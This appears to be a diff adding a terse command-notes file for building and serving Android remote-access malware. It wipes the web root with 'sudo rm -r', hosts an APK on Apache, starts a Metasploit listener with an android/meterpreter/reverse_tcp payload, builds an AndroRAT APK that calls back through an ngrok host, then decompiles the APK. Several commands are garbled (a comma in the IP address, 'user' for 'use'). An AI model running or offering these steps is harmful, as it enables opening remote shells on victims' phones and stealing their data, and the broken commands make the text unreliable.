@@ -1,0 +1,29 @@
+sudo rm -r /var/www/html*
+sudo cp /home/user/Desktop/andro-lan.apk /var/www/html/
+sudo service apache 
+
+msfconsole -q
+user multi/handler
+set payload android/meterpreter/reverse_tcp
+set LHOST 192,168.0.48
+set LPORT 9090
+show advanced
+set exitonsession false
+exploit -j
+
+
+python3 androRAT.py --build -i 0.tcp.in.ngrok.io 15103 -o ~/Desktop/andro-wan.apk
+
+ http://127.0.0.1:4040  ngrok 
+ 
+ file andro-wan.apk
+ 
+ unzip andro-wan.apk -d apk-extracted
+ ls
+ cd apk-extracted
+ ls
+ d2j-dex2jar classes.dex -o andro-byte-code.jar
+ ls
+ jd-gui
+ sudo apt install jd-gui -y
+ jd-gui andro-byte-code.jar
